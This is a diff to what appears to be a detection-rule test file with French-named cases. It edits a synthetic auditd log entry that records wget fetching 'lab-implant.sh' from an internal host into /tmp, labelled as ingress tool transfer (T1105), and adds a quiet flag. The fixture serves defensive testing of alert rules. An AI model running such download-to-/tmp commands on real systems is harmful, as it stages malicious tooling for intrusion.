@@ -105,7 +105,7 @@
 - name: Outil téléchargé vers /tmp avec wget (T1105)
   location: /var/log/audit/audit.log
   log_format: audit
-  log: 'type=SYSCALL msg=audit(1764318700.800:1100): arch=c000003e syscall=59 success=yes exit=0 a0=55d0c2a1b2c0 a1=55d0c2a1b300 a2=55d0c2a1b340 a3=0 items=2 ppid=2900 pid=2910 auid=1001 uid=1001 gid=1001 euid=1001 suid=1001 fsuid=1001 egid=1001 sgid=1001 fsgid=1001 tty=pts0 ses=7 comm="wget" exe="/usr/bin/wget" subj=unconfined key="exec_tools" type=EXECVE msg=audit(1764318700.800:1100): argc=4 a0="wget" a1="-O" a2="/tmp/lab-implant.sh" a3="http://192.168.10.10:8080/lab-implant.sh" type=CWD msg=audit(1764318700.800:1100): cwd="/home/webadmin"'
+  log: 'type=SYSCALL msg=audit(1764318700.800:1100): arch=c000003e syscall=59 success=yes exit=0 a0=55d0c2a1b2c0 a1=55d0c2a1b300 a2=55d0c2a1b340 a3=0 items=2 ppid=2900 pid=2910 auid=1001 uid=1001 gid=1001 euid=1001 suid=1001 fsuid=1001 egid=1001 sgid=1001 fsgid=1001 tty=pts0 ses=7 comm="wget" exe="/usr/bin/wget" subj=unconfined key="exec_tools" type=EXECVE msg=audit(1764318700.800:1100): argc=5 a0="wget" a1="-q" a2="-O" a3="/tmp/lab-implant.sh" a4="http://192.168.10.10:8080/lab-implant.sh" type=CWD msg=audit(1764318700.800:1100): cwd="/home/webadmin"'
   expected_rule: 100112
 
 - name: Pulvérisation de mots de passe sur des comptes multiples
